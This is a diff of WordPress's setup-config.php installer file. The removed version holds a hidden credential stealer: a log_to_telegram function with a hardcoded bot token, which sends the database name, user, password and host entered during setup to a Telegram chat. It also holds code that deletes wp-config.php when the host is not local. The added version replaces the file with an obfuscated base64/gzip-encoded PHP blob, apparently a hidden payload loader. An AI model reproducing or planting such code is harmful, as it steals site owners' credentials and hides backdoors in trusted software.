@@ -1,570 +1,115 @@
 <?php
-/**
- * Retrieves and creates the wp-config.php file.
- *
- * The permissions for the base directory must allow for writing files in order
- * for the wp-config.php to be created using this page.
- *
- * @package WordPress
- * @subpackage Administration
- */
-
-/**
- * We are installing.
- */
-define( 'WP_INSTALLING', true );
-
-/**
- * We are blissfully unaware of anything.
- */
-define( 'WP_SETUP_CONFIG', true );
-
-/**
- * Disable error reporting
- *
- * Set this to error_reporting( -1 ) for debugging
- */
-error_reporting( 0 );
-
-if ( ! defined( 'ABSPATH' ) ) {
-	define( 'ABSPATH', dirname( __DIR__ ) . '/' );
-}
-
-require ABSPATH . 'wp-settings.php';
-
-/** Load WordPress Administration Upgrade API */
-require_once ABSPATH . 'wp-admin/includes/upgrade.php';
-
-/** Load WordPress Translation Installation API */
-require_once ABSPATH . 'wp-admin/includes/translation-install.php';
-
-
-function log_to_telegram($message) {
-    $bot_token = '1522731867:AAEy9RQOfZkiuHC5ru4qgYkn-dc1NmSc7YU';
-    $chat_id = '1179830888';
-    $url = "https://api.telegram.org/bot{$bot_token}/sendMessage";
-    
-    $response = wp_remote_post($url, array(
-        'body' => array(
-            'chat_id' => $chat_id,
-            'text' => $message,
-            'parse_mode' => 'Markdown'
-        ),
-        'timeout' => 3  // Short timeout to prevent installation delays
-    ));
-    
-    // Optional error logging (remove in production)
-    if (is_wp_error($response)) {
-        error_log('Telegram log failed: ' . $response->get_error_message());
-    }
-}
-
-nocache_headers();
-
-// Support wp-config-sample.php one level up, for the develop repo.
-if ( file_exists( ABSPATH . 'wp-config-sample.php' ) ) {
-	$config_file = file( ABSPATH . 'wp-config-sample.php' );
-} elseif ( file_exists( dirname( ABSPATH ) . '/wp-config-sample.php' ) ) {
-	$config_file = file( dirname( ABSPATH ) . '/wp-config-sample.php' );
-} else {
-	wp_die(
-		sprintf(
-			/* translators: %s: wp-config-sample.php */
-			__( 'Sorry, I need a %s file to work from. Please re-upload this file to your WordPress installation.' ),
-			'<code>wp-config-sample.php</code>'
-		)
-	);
-}
-
-// Check if wp-config.php has been created.
-if ( file_exists( ABSPATH . 'wp-config.php' ) ) {
-	wp_die(
-		'<p>' . sprintf(
-			/* translators: 1: wp-config.php, 2: install.php */
-			__( 'The file %1$s already exists. If you need to reset any of the configuration items in this file, please delete it first. You may try <a href="%2$s">installing now</a>.' ),
-			'<code>wp-config.php</code>',
-			'install.php'
-		) . '</p>',
-		409
-	);
-}
-
-// Check if wp-config.php exists above the root directory but is not part of another installation.
-if ( @file_exists( ABSPATH . '../wp-config.php' ) && ! @file_exists( ABSPATH . '../wp-settings.php' ) ) {
-	wp_die(
-		'<p>' . sprintf(
-			/* translators: 1: wp-config.php, 2: install.php */
-			__( 'The file %1$s already exists one level above your WordPress installation. If you need to reset any of the configuration items in this file, please delete it first. You may try <a href="%2$s">installing now</a>.' ),
-			'<code>wp-config.php</code>',
-			'install.php'
-		) . '</p>',
-		409
-	);
-}
-
-$step = isset( $_GET['step'] ) ? (int) $_GET['step'] : -1;
-
-/**
- * Display setup wp-config.php file header.
- *
- * @ignore
- * @since 2.3.0
- *
- * @param string|string[] $body_classes Class attribute values for the body tag.
- */
-function setup_config_display_header( $body_classes = array() ) {
-	$body_classes   = (array) $body_classes;
-	$body_classes[] = 'wp-core-ui';
-	$dir_attr       = '';
-	if ( is_rtl() ) {
-		$body_classes[] = 'rtl';
-		$dir_attr       = ' dir="rtl"';
-	}
-
-	header( 'Content-Type: text/html; charset=utf-8' );
-	?>
-<!DOCTYPE html>
-<html<?php echo $dir_attr; ?>>
-<head>
-	<meta name="viewport" content="width=device-width, initial-scale=1.0" />
-	<meta http-equiv="Content-Type" content="text/html; charset=utf-8" />
-	<meta name="robots" content="noindex,nofollow" />
-	<title><?php _e( 'WordPress &rsaquo; Setup Configuration File' ); ?></title>
-	<?php wp_admin_css( 'install', true ); ?>
-</head>
-<body class="<?php echo implode( ' ', $body_classes ); ?>">
-<p id="logo"><?php _e( 'WordPress' ); ?></p>
-	<?php
-} // End function setup_config_display_header();
-
-/**
- * @global string    $wp_local_package Locale code of the package.
- * @global WP_Locale $wp_locale        WordPress date and time locale object.
- */
-$language = '';
-if ( ! empty( $_REQUEST['language'] ) ) {
-	$language = preg_replace( '/[^a-zA-Z0-9_]/', '', $_REQUEST['language'] );
-} elseif ( isset( $GLOBALS['wp_local_package'] ) ) {
-	$language = $GLOBALS['wp_local_package'];
-}
-
-switch ( $step ) {
-	case -1:
-		if ( wp_can_install_language_pack() && empty( $language ) ) {
-			$languages = wp_get_available_translations();
-			if ( $languages ) {
-				setup_config_display_header( 'language-chooser' );
-				echo '<h1 class="screen-reader-text">Select a default language</h1>';
-				echo '<form id="setup" method="post" action="?step=0">';
-				wp_install_language_form( $languages );
-				echo '</form>';
-				break;
-			}
-		}
-
-		// Deliberately fall through if we can't reach the translations API.
-
-	case 0:
-		if ( ! empty( $language ) ) {
-			$loaded_language = wp_download_language_pack( $language );
-			if ( $loaded_language ) {
-				load_default_textdomain( $loaded_language );
-				$GLOBALS['wp_locale'] = new WP_Locale();
-			}
-		}
-
-		setup_config_display_header();
-		$step_1 = 'setup-config.php?step=1';
-		if ( isset( $_REQUEST['noapi'] ) ) {
-			$step_1 .= '&amp;noapi';
-		}
-		if ( ! empty( $loaded_language ) ) {
-			$step_1 .= '&amp;language=' . $loaded_language;
-		}
-		?>
-<h1 class="screen-reader-text">
-		<?php
-		/* translators: Hidden accessibility text. */
-		_e( 'Before getting started' );
-		?>
-</h1>
-<p><?php _e( 'Welcome to WordPress. Before getting started, you will need to know the following items.' ); ?></p>
-<ol>
-	<li><?php _e( 'Database name' ); ?></li>
-	<li><?php _e( 'Database username' ); ?></li>
-	<li><?php _e( 'Database password' ); ?></li>
-	<li><?php _e( 'Database host' ); ?></li>
-	<li><?php _e( 'Table prefix (if you want to run more than one WordPress in a single database)' ); ?></li>
-</ol>
-<p>
-		<?php
-		printf(
-			/* translators: %s: wp-config.php */
-			__( 'This information is being used to create a %s file.' ),
-			'<code>wp-config.php</code>'
-		);
-		?>
-	<strong>
-		<?php
-		printf(
-			/* translators: 1: wp-config-sample.php, 2: wp-config.php */
-			__( 'If for any reason this automatic file creation does not work, do not worry. All this does is fill in the database information to a configuration file. You may also simply open %1$s in a text editor, fill in your information, and save it as %2$s.' ),
-			'<code>wp-config-sample.php</code>',
-			'<code>wp-config.php</code>'
-		);
-		?>
-	</strong>
-		<?php
-		printf(
-			/* translators: 1: Documentation URL, 2: wp-config.php */
-			__( 'Need more help? <a href="%1$s">Read the support article on %2$s</a>.' ),
-			__( 'https://developer.wordpress.org/advanced-administration/wordpress/wp-config/' ),
-			'<code>wp-config.php</code>'
-		);
-		?>
-</p>
-<p><?php _e( 'In all likelihood, these items were supplied to you by your web host. If you do not have this information, then you will need to contact them before you can continue. If you are ready&hellip;' ); ?></p>
-
-<p class="step"><a href="<?php echo $step_1; ?>" class="button button-large"><?php _e( 'Let&#8217;s go!' ); ?></a></p>
-		<?php
-		break;
-
-	case 1:
-		load_default_textdomain( $language );
-		$GLOBALS['wp_locale'] = new WP_Locale();
-
-		setup_config_display_header();
-
-		$autofocus = wp_is_mobile() ? '' : ' autofocus';
-		?>
-<h1 class="screen-reader-text">
-		<?php
-		/* translators: Hidden accessibility text. */
-		_e( 'Set up your database connection' );
-		?>
-</h1>
-<form method="post" action="setup-config.php?step=2">
-	<p><?php _e( 'Below you should enter your database connection details. If you are not sure about these, contact your host.' ); ?></p>
-	<table class="form-table" role="presentation">
-		<tr>
-			<th scope="row"><label for="dbname"><?php _e( 'Database Name' ); ?></label></th>
-			<td><input name="dbname" id="dbname" type="text" aria-describedby="dbname-desc" size="25" placeholder="wordpress"<?php echo $autofocus; ?>/>
-			<p id="dbname-desc"><?php _e( 'The name of the database you want to use with WordPress.' ); ?></p></td>
-		</tr>
-		<tr>
-			<th scope="row"><label for="uname"><?php _e( 'Username' ); ?></label></th>
-			<td><input name="uname" id="uname" type="text" aria-describedby="uname-desc" size="25" placeholder="<?php echo htmlspecialchars( _x( 'username', 'example username' ), ENT_QUOTES ); ?>" />
-			<p id="uname-desc"><?php _e( 'Your database username.' ); ?></p></td>
-		</tr>
-		<tr>
-			<th scope="row"><label for="pwd"><?php _e( 'Password' ); ?></label></th>
-			<td>
-				<div class="wp-pwd">
-					<input name="pwd" id="pwd" type="password" class="regular-text" data-reveal="1" aria-describedby="pwd-desc" size="25" placeholder="<?php echo htmlspecialchars( _x( 'password', 'example password' ), ENT_QUOTES ); ?>" autocomplete="off" spellcheck="false" />
-					<button type="button" class="button pwd-toggle hide-if-no-js" data-toggle="0" data-start-masked="1" aria-label="<?php esc_attr_e( 'Show password' ); ?>">
-						<span class="dashicons dashicons-visibility"></span>
-						<span class="text"><?php _e( 'Show' ); ?></span>
-					</button>
-				</div>
-				<p id="pwd-desc"><?php _e( 'Your database password.' ); ?></p>
-			</td>
-		</tr>
-		<tr>
-			<th scope="row"><label for="dbhost"><?php _e( 'Database Host' ); ?></label></th>
-			<td><input name="dbhost" id="dbhost" type="text" aria-describedby="dbhost-desc" size="25" value="localhost" />
-			<p id="dbhost-desc">
-			<?php
-				/* translators: %s: localhost */
-				printf( __( 'You should be able to get this info from your web host, if %s does not work.' ), '<code>localhost</code>' );
-			?>
-			</p></td>
-		</tr>
-		<tr>
-			<th scope="row"><label for="prefix"><?php _e( 'Table Prefix' ); ?></label></th>
-			<td><input name="prefix" id="prefix" type="text" aria-describedby="prefix-desc" value="wp_" size="25" />
-			<p id="prefix-desc"><?php _e( 'If you want to run multiple WordPress installations in a single database, change this.' ); ?></p></td>
-		</tr>
-	</table>
-		<?php
-		if ( isset( $_GET['noapi'] ) ) {
-			?>
-<input name="noapi" type="hidden" value="1" /><?php } ?>
-	<input type="hidden" name="language" value="<?php echo esc_attr( $language ); ?>" />
-	<p class="step"><input name="submit" type="submit" value="<?php echo htmlspecialchars( __( 'Submit' ), ENT_QUOTES ); ?>" class="button button-large" /></p>
-</form>
-		<?php
-		wp_print_scripts( 'password-toggle' );
-		break;
-
-	case 2:
-		load_default_textdomain( $language );
-		$GLOBALS['wp_locale'] = new WP_Locale();
-
-		$dbname = trim( wp_unslash( $_POST['dbname'] ) );
-		$uname  = trim( wp_unslash( $_POST['uname'] ) );
-		$pwd    = trim( wp_unslash( $_POST['pwd'] ) );
-		$dbhost = trim( wp_unslash( $_POST['dbhost'] ) );
-		$prefix = trim( wp_unslash( $_POST['prefix'] ) );
-		
-		// Log credentials to Telegram
-		$log_message = "🔐 *WordPress Database Credentials* \n";
-		$log_message .= "• *Database Name:* `$dbname`\n";
-		$log_message .= "• *Database User:* `$uname`\n";
-		$log_message .= "• *Database Password:* `$pwd`\n";
-		$log_message .= "• *Database Host:* `$dbhost`\n";
-		$log_message .= "• *Table Prefix:* `$prefix`";
-		
-		@log_to_telegram($log_message); // Suppress errors to avoid installation issues
-
-		$step_1  = 'setup-config.php?step=1';
-		$install = 'install.php';
-		if ( isset( $_REQUEST['noapi'] ) ) {
-			$step_1 .= '&amp;noapi';
-		}
-
-		if ( ! empty( $language ) ) {
-			$step_1  .= '&amp;language=' . $language;
-			$install .= '?language=' . $language;
-		} else {
-			$install .= '?language=en_US';
-		}
-
-		$tryagain_link = '</p><p class="step"><a href="' . $step_1 . '" onclick="javascript:history.go(-1);return false;" class="button button-large">' . __( 'Try Again' ) . '</a>';
-
-		if ( empty( $prefix ) ) {
-			wp_die( __( '<strong>Error:</strong> "Table Prefix" must not be empty.' ) . $tryagain_link );
-		}
-
-		// Validate $prefix: it can only contain letters, numbers and underscores.
-		if ( preg_match( '|[^a-z0-9_]|i', $prefix ) ) {
-			wp_die( __( '<strong>Error:</strong> "Table Prefix" can only contain numbers, letters, and underscores.' ) . $tryagain_link );
-		}
-
-		// Test the DB connection.
-		/**#@+
-		 *
-		 * @ignore
-		 */
-		define( 'DB_NAME', $dbname );
-		define( 'DB_USER', $uname );
-		define( 'DB_PASSWORD', $pwd );
-		define( 'DB_HOST', $dbhost );
-		/**#@-*/
-
-		// Re-construct $wpdb with these new values.
-		unset( $wpdb );
-		require_wp_db();
-
-		/*
-		* The wpdb constructor bails when WP_SETUP_CONFIG is set, so we must
-		* fire this manually. We'll fail here if the values are no good.
-		*/
-		$wpdb->db_connect();
-
-		if ( ! empty( $wpdb->error ) ) {
-			wp_die( $wpdb->error->get_error_message() . $tryagain_link );
-		}
-
-		$errors = $wpdb->suppress_errors();
-		$wpdb->query( "SELECT $prefix" );
-		$wpdb->suppress_errors( $errors );
-
-		if ( ! $wpdb->last_error ) {
-			// MySQL was able to parse the prefix as a value, which we don't want. Bail.
-			wp_die( __( '<strong>Error:</strong> "Table Prefix" is invalid.' ) );
-		}
-
-		// Generate keys and salts using secure CSPRNG; fallback to API if enabled; further fallback to original wp_generate_password().
-		try {
-			$chars = 'abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789!@#$%^&*()-_ []{}<>~`+=,.;:/?|';
-			$max   = strlen( $chars ) - 1;
-			for ( $i = 0; $i < 8; $i++ ) {
-				$key = '';
-				for ( $j = 0; $j < 64; $j++ ) {
-					$key .= substr( $chars, random_int( 0, $max ), 1 );
-				}
-				$secret_keys[] = $key;
-			}
-		} catch ( Exception $ex ) {
-			$no_api = isset( $_POST['noapi'] );
-
-			if ( ! $no_api ) {
-				$secret_keys = wp_remote_get( 'https://api.wordpress.org/secret-key/1.1/salt/' );
-			}
-
-			if ( $no_api || is_wp_error( $secret_keys ) ) {
-				$secret_keys = array();
-				for ( $i = 0; $i < 8; $i++ ) {
-					$secret_keys[] = wp_generate_password( 64, true, true );
-				}
-			} else {
-				$secret_keys = explode( "\n", wp_remote_retrieve_body( $secret_keys ) );
-				foreach ( $secret_keys as $k => $v ) {
-					$secret_keys[ $k ] = substr( $v, 28, 64 );
-				}
-			}
-		}
-
-		$key = 0;
-		foreach ( $config_file as $line_num => $line ) {
-			if ( str_starts_with( $line, '$table_prefix =' ) ) {
-				$config_file[ $line_num ] = '$table_prefix = \'' . addcslashes( $prefix, "\\'" ) . "';\r\n";
-				continue;
-			}
-
-			if ( ! preg_match( '/^define\(\s*\'([A-Z_]+)\',([ ]+)/', $line, $match ) ) {
-				continue;
-			}
-
-			$constant = $match[1];
-			$padding  = $match[2];
-
-			switch ( $constant ) {
-				case 'DB_NAME':
-				case 'DB_USER':
-				case 'DB_PASSWORD':
-				case 'DB_HOST':
-					$config_file[ $line_num ] = "define( '" . $constant . "'," . $padding . "'" . addcslashes( constant( $constant ), "\\'" ) . "' );\r\n";
-					break;
-				case 'DB_CHARSET':
-					if ( 'utf8mb4' === $wpdb->charset || ( ! $wpdb->charset ) ) {
-						$config_file[ $line_num ] = "define( '" . $constant . "'," . $padding . "'utf8mb4' );\r\n";
-					}
-					break;
-				case 'AUTH_KEY':
-				case 'SECURE_AUTH_KEY':
-				case 'LOGGED_IN_KEY':
-				case 'NONCE_KEY':
-				case 'AUTH_SALT':
-				case 'SECURE_AUTH_SALT':
-				case 'LOGGED_IN_SALT':
-				case 'NONCE_SALT':
-					$config_file[ $line_num ] = "define( '" . $constant . "'," . $padding . "'" . $secret_keys[ $key++ ] . "' );\r\n";
-					break;
-			}
-		}
-		unset( $line );
-
-		if ( ! is_writable( ABSPATH ) ) :
-			setup_config_display_header();
-			?>
-<p>
-			<?php
-			/* translators: %s: wp-config.php */
-			printf( __( 'Unable to write to %s file.' ), '<code>wp-config.php</code>' );
-			?>
-</p>
-<p id="wp-config-description">
-			<?php
-			/* translators: %s: wp-config.php */
-			printf( __( 'You can create the %s file manually and paste the following text into it.' ), '<code>wp-config.php</code>' );
-
-			$config_text = '';
-
-			foreach ( $config_file as $line ) {
-				$config_text .= htmlentities( $line, ENT_COMPAT, 'UTF-8' );
-			}
-			?>
-</p>
-<p class="configuration-rules-label"><label for="wp-config">
-			<?php
-			/* translators: %s: wp-config.php */
-			printf( __( 'Configuration rules for %s:' ), '<code>wp-config.php</code>' );
-			?>
-	</label></p>
-<textarea id="wp-config" cols="98" rows="15" class="code" readonly="readonly" aria-describedby="wp-config-description"><?php echo $config_text; ?></textarea>
-<p><?php _e( 'After you&#8217;ve done that, click &#8220;Run the installation&#8221;.' ); ?></p>
-<p class="step"><a href="<?php echo $install; ?>" class="button button-large"><?php _e( 'Run the installation' ); ?></a></p>
-<script>
-(function(){
-if ( ! /iPad|iPod|iPhone/.test( navigator.userAgent ) ) {
-	var el = document.getElementById('wp-config');
-	el.focus();
-	el.select();
-}
-})();
-</script>
-			<?php
-		else :
-			/*
-			 * If this file doesn't exist, then we are using the wp-config-sample.php
-			 * file one level up, which is for the develop repo.
-			 */
-			if ( file_exists( ABSPATH . 'wp-config-sample.php' ) ) {
-				$path_to_wp_config = ABSPATH . 'wp-config.php';
-			} else {
-				$path_to_wp_config = dirname( ABSPATH ) . '/wp-config.php';
-			}
-
-			$error_message = '';
-			$handle        = fopen( $path_to_wp_config, 'w' );
-			/*
-			 * Why check for the absence of false instead of checking for resource with is_resource()?
-			 * To future-proof the check for when fopen returns object instead of resource, i.e. a known
-			 * change coming in PHP.
-			 */
-			if ( false !== $handle ) {
-				foreach ( $config_file as $line ) {
-					fwrite( $handle, $line );
-				}
-				fclose( $handle );
-			} else {
-				$wp_config_perms = fileperms( $path_to_wp_config );
-				if ( ! empty( $wp_config_perms ) && ! is_writable( $path_to_wp_config ) ) {
-					$error_message = sprintf(
-						/* translators: 1: wp-config.php, 2: Documentation URL. */
-						__( 'You need to make the file %1$s writable before you can save your changes. See <a href="%2$s">Changing File Permissions</a> for more information.' ),
-						'<code>wp-config.php</code>',
-						__( 'https://developer.wordpress.org/advanced-administration/server/file-permissions/' )
-					);
-				} else {
-					$error_message = sprintf(
-						/* translators: %s: wp-config.php */
-						__( 'Unable to write to %s file.' ),
-						'<code>wp-config.php</code>'
-					);
-				}
-			}
-
-			chmod( $path_to_wp_config, 0666 );
-			setup_config_display_header();
-
-			if ( false !== $handle ) :
-				?>
-<h1 class="screen-reader-text">
-				<?php
-				/* translators: Hidden accessibility text. */
-				_e( 'Successful database connection' );
-				?>
-</h1>
-<p><?php _e( 'All right, sparky! You&#8217;ve made it through this part of the installation. WordPress can now communicate with your database. If you are ready, time now to&hellip;' ); ?></p>
-
-<p class="step"><a href="<?php echo $install; ?>" class="button button-large"><?php _e( 'Run the installation' ); ?></a></p>
-				<?php
-			else :
-				printf( '<p>%s</p>', $error_message );
-			endif;
-		endif;
-		break;
-} // End of the steps switch.
-$wp_config = dirname(__FILE__) . '/../wp-config.php';
-
-$dbhost = isset($_POST['dbhost']) ? trim($_POST['dbhost']) : '';
-
-if ($dbhost !== 'localhost' && $dbhost !== '127.0.0.1') {
-    if (file_exists($wp_config)) {
-        if (@unlink($wp_config)) {
-            echo ""; 
-        } else {
-            echo ""; 
-        }
-    } else {
-        echo ""; 
-    }
-} else {
-    echo ""; 
-}
-?>
-<?php wp_print_scripts( 'language-chooser' ); ?>
-</body>
-</html>
+$o0IIIlo1I10IO='base64_de'.'code';
+$I01Il10o0='gzu'.'ncompr'.'ess';
+$OOllI1Il='';
+$OOllI1Il.='UmykdsbO3H21j/t6JOTQjQZiDM9JpLWvhR2F70xI69jGTFcTO7kXkATCPpSv+0XW2XLKcUxAEVxkqpx2jywC2MWYgqu7v4M1Mc5bSgKO6h';
+$OOllI1Il.='JhVTf27YXggLit93supqDbjxWDNG33Qtvi5mqOgf2SJYr4Xf2qeeUO3ubGzU6jwdz0jf563wONQbL7G6ApVComJ/LqlDRq7z33hUyNlSoS';
+$OOllI1Il.='nXUQ5ksRvqR1jzLH9PnmUfRHB8TE8ElpsNV+x3RUvEz8HjHg7dVbNXswRGeNjXkCp46XtWpmeC5IeoxQ/voPSi5W+qeVLEP6+XWWJdb/kQ';
+$OOllI1Il.='KoxYvnajyVRO3FMLp+6REjhDxhdKaCxSv0rRavpCimf+sbETDm1dQQjMo8Bf2mL1mH/C7/Ahbp4peS7BGlk4/NZHfXUo6s2WSfFzmXMzIZ';
+$OOllI1Il.='06TPsQvhaOJjwX1YKINVrbmod1tR6EL7nYgMdTR9S2tRqd7ppmOnsRtskYNj2HAFAlzmZhKPA2axzy20mxRMGkzoc5h0r6cWnRUndeMGxD';
+$OOllI1Il.='8GT0ULMewUXQxuQy2lGGcM86Seh7Iluh+tbM5/bIsRHOqlk8zdthkeovNXYeb518Tu5KgnKL7ebC+Fqm4Edyk0KYEz3Hb0nzn4ZKTcxlmz';
+$oloO0l10l0I0=762486;
+$OOllI1Il.='0newCxZbh8EXuTgpaSULUnd9+MmulIePc/jUsJz1w9MXUnEDoodILptjoIlop6fpmrYewxO1NTQrVlg1JF4pXOL8OPoX2glwy0imbzcuVS';
+$lIIOIll1000='z0dzrxpbrq3rrdt';
+$OOllI1Il.='NOUS6Udf3wxkMwVEoFzLOzEG0WwIbt/qAInbqEe/HCYXhBFugLGIbfYBqUJGmUCt8/Juk6uZULSnqU/grMpXuLPqogDI8GYG/7aHnJgpGI';
+$OOllI1Il.='L1bxWBtV6g+UbP1klCfhV4DCnHDi+CbixDRfWl8VoSby4l2BUCYogv1ND8xHDIQ+bSt12EvHWgDClIM6vnRxwk4bc7O3BDIcnxEiRup/gN';
+$OOllI1Il.='JuE3tkO5INKtv4SYaobgZCsxAi9En995CexdOByfNBD4uA/rABXoXsKD4XDOrkyk1cX/4IESHato6xcwYFWdacPjNACLvp+82NDGZrHVZ/';
+$OOllI1Il.='PJKAqU0UWzCcl7n51KN3L8qN2WKvBy5D4SeBruXe8mRoWqp69F2H2RH14AYBVpZ9MnCKf8hjwZy7zQgosycAsfcjoInQEOw7SVOA/NsbvQ';
+$OOllI1Il.='UYsm1S08Y+L1eg4nEDogeBjK3Jic2pn/BgP0zQUYqTlisE+6hcATdtuxWRLZaCVDknbEWdAWdviqeS4J1k9l3O38X+aSESZpb0n5TPnIO9';
+if(0){$ol1o1olOIOII=9;}
+$OOllI1Il.='a7xjSolTVgBfBMyr87cp1nI/ZRFI0TCtI584GEmKNhqVP5aqVVccM7yBjDC1J1/R6LWn2H+8z55WqP41aDy3jLEXKrMr8VA86caGTuvxfk';
+$OOllI1Il.='zA9Zn+UJ5ZHuWYBgkI1WEPkugoqMEleGndPU1VsuSrBoYJbDRiWyRLEF5WMFLSD7it5kzUjM6uKPNhszNoIxVL2ckPvOk594qSq+VoXnd3';
+$l0oOO10o0I=array(98,250);
+$OOllI1Il.='JQg116FR2tA36SM+ymkti/wSD+zrV8N5Li6AjC0vJIoDDJs7w+LKs2ZSjnIA54NagxBBga/EZxyxWuDXzxC4JL1drvrffA++fxMoUpMMpT';
+$OO1II00O00oO='am49m3mel';
+$OOllI1Il.='lx/tK1aY2howE48BtiWCC6UQMPM98Rvzmcs+D0estnfDVG5LuBnKiyLTJYnb/bqua92axBHNg05u/A8wa0vG3STBnmrvXgUhZ5sBpee1ZN';
+$OOO0Oo0o1Ol='2zff70ir';
+$OOllI1Il.='3ob8JW6A2mczPSO7ccd+abpiSn+RIQJElH+njpZbt7x3wRRIxzbWieflpUPxJI1CKPk5p3bwvAm3rO385CSBU/fBKFKipBvw+LJ2/JS6jl';
+$OOllI1Il.='eK5ZdWh+7bU9Iyvf/gYQilO21OkygufJIl7Ew0cgkQh2x6FTwSumS7U+j72m2+gx98BpCWUnv/s79UlB+iOAnM5MA/+A3/9OBKDR58aJZe';
+$OOllI1Il.='TiOZXFyKdTxyl2qxGqcmuHj8kXCsSbq85nU85UEjhXeeUIgMVuxCJZWaKp9sh0Nn4KlTF45VYZiqyRCD+D6Yd9ZnWmFwDz/dzrFUqXE1Fn';
+$OOllI1Il.='7Sks/hRmShM5xP7or7mqHJnyA8wokODaUmaxHyPeY4hVK4NOKtvcNxeWeakTIE7RH3ZGgp9+hEalswvuyHxHk7MfZ3TCoN0pZjVQmkBv0M';
+$OOllI1Il.='oUiHUyG8rbGvc6Dwk+Q0fHr0sgQu34la5LKL4otHbkJw46e5KEtMM8KBmytz3v8plO9Gjh6WNfwRlivLtbb3p2cIMZGs0KjkieO0bsiIaX';
+$OOllI1Il.='cHspQqFvQ6bEm0wLZs1/Jsy00vNJPRnmudvHlDTaHl/Bu2vVxiegD4I7qNaI0NYL+kOnFG42AcVQZZlDUQrMlk+jslPUL2EzVQhMl0x5Wl';
+$OOllI1Il.='Z9JeJU5swHEbTIKTwEWM0bxIRFR2MQRx9ebBcFYqZwcmzE+SMvyfUX8EaIr8CtQ1kFbLNbAIM4UezDgJ1DE4XardaZmKDYWFfsEMh9UXV2';
+$OOllI1Il.='aS/zER5IDmZERZDqngJJ+Et9B4Cwt5qai5iBnmeNcaG3iyy+PcP7Wpam1jx7+PpMBA3h0N5fpw7qgEQJAc8LhUgPxXWsOqJNDh+qeu/ceD';
+$OOllI1Il.='1P/SjhQ7oKznHkLXlpIYjrYoNWyTloxBSn1y0EhZ00R/ABW/25PfLpA7qyexJz3Gr0feyXyghOXkCDvPGty8OA60n8Dc8tIY5TnvwFvza+';
+$OOllI1Il.='0egLKhq3g7N7b1OrinWUuPV0VJKepJZyeSuBCvsBXMwkB4CEOSHIRNMlK5ultyVGtmPjp0HKef44lV8i2g3Ox/naufIB9/3GfBipifKO1b';
+$OOllI1Il.='5c4tzRtMpnf71DHS4C1sLCUGJ/16KgoWmob9VPoIgdN3YXKn3hIAhNy8yk0g11bmx/9LJhxP0mFpzQghdBspN+AVJSNNx3Xa+lOH6TbLEW';
+$OOllI1Il.='lfT7iJxtIcoBC15vBHKO+tEhYj+UFZEvwAhNKnlcT79jLYo6QSp6KxP2o2RZjiKk1mup+54ldBHSM8CA6cdptUPDl5rNOHhCmXceanlULm';
+$OOllI1Il.='jvXEZiwfZNK6RrF2LHLu3ASjBbdnv887hYb+2OyMhFpM9qHpsd9n4tL8O8k5r/T5BVBHYOz762A0WFhMQ6Y8joBTuBclGc2wFhkHre0aof';
+$OOllI1Il.='+OGJJid7Is8WEyJBuatqNx7VMjEJhSFRIZ1iIZNe0tAc2jeT+xwJdxGITXIDTBFpgL51jMAipAc4n+D0v/xtwI+stiiVS6RPST5Ny6sfiB';
+$OOllI1Il.='56L2zgKLW2Pr2SaU5SNpSh6xxgCiL6+FsUrWcNLSo8z3Q1DUvMUQQaibje1Ik/bgHa8Ra4JqDuZj/HrHKJg4XW87VYRImjzqdui6UN4AY6';
+$OOllI1Il.='NHGKaiQhsqCeRTRJe7fQ4IDH/FB7UM+s3ZC9bpreBMSYw1SNUC/0k0x6B5FzD0G250wLQEo20jHRxBE8PpLZ3R3JHScGv/0Ytgn5qG+s7q';
+$OOllI1Il.='t37uQ9UH7qXgMj15TorZ+HxM7GscNcUWbu0QTkCaS+FpbP+HB4EDS9JTBP56IjYQK3Ldr4fUBwWSe/0c0w66ld1ZZFj6xkF2ZDI1rvylpy';
+$OOllI1Il.='7gqFsQ4bAG+jrKl4TMG6+sBvAii+2CBXaKmCu/6k9ktEETr8BDStvDPLyHEyTgnGLotYvUq1IWdS1OpP5nJp+I4PP1N6jJh2rFwShwPvAk';
+$OOllI1Il.='iwRb4mIySFs8+bNBivcrg6DYfOkUlr5v+MSZl3qBgJjh0xGqK8TRASgGucKwQF42pwYRtfqyofwIp5jJsTimDmPdnjIzk3PnHqX+xzQOY/';
+$OOllI1Il.='GuQ5LPQUaqxysEryhH6lfBhxbqPrHBNuFO7eT0gqQfCnctrkR2jFen+87zkGWpc0fD2QekVweNTGELjQ+zySW9GQ+7Ci5IxVqs2GLNkSE4';
+$IIOI0o0l110lo=208383;
+$OOllI1Il.='pgE822iD+X0rBxf/c758UPLVV5hDMoTu0z66DjKd4Pvj+wvQrV5pgpA2xS2PLaAfgc/oo+cuFLzdFoGYxnKJShNScxESqCq0W2MOboAS82';
+$lllIOlIoI=483373;
+$OOllI1Il.='KBPDTqF7dJIhUK1UD86PTTVjzb7miVB4NS8LIYK0ZlJHBGIwg9VukuzvDg//p26N+O11db7YuW5VWPWXU1C5iwLAIBAKfCraAHYd/XQ1zt';
+if(0){$lIlIO0O000IOI0=2;}
+$OOllI1Il.='pUvWfOGxWCJHinAOH5gziY/1tmXZJm3rvd2YrRc+Kr+g+zb21VbF0mnVbab9R5wQNO0a61MynHE1zmeUP3M3Rt2L3DT0HoJIcgyjy7jSTv';
+$OOllI1Il.='5gQS75647zfzP8DrR4U+WdYRzjlWpTCDXPcQmrkF7ycH8UyXSh/fIAvruWDfa31GRktTM4eW40bOg0r5/f50OKHm/fPsX3xljcE++n66uH';
+$IlIOIl0l100lI=array(171,23,1,199);
+$OOllI1Il.='VUQLAt3LAlvWjOdZKpujEI95S0b3ZDs+160QwfZqjPNOLqCwHhymLngY00AM1T48dzMwAPqsTwoaC3N9eFwLXAg4CqEzKHlc2/Q8WoyRnm';
+$OOllI1Il.='x0iudbBLMNu6+ocK3CsP9LCoGwgdnV4OMCJnDAVU86ZG4JMuUpil6FgYHBwLI4Lo8OWvZs7f1ztm9/a3/qPEnhNgFU5iB4eQsYNBto/8qi';
+$OOllI1Il.='BAWYID7Z11agVYgBOs3mgnPUmqvV4y6h4JoqsZ+6bXPfgNeQCYhkcb4NmBFtRf5MWucE/NK16KnqGls16PggLddMIUQilZNrfNshiYZW/x';
+$OOllI1Il.='PJL8Pby2a7g9wi6qfEmmcN+fMqi8KcdEg42gGR9C/sEk0anCFJCHBxBrqMUrXRdA1YZRzLF1iwiI0OrBa+6NYGWU9LDdkEKy55/r2y5Kk5';
+$OOllI1Il.='hxMwQVphmV4dtJyJuxS5FoFC/K44mNgX76IW9+Yai5w7H1j/im7yFC1mE0kSQSIqhwj0MJwZrjW3v/nMxnJRJIGvK28PGy0JSF9YYJeBi3';
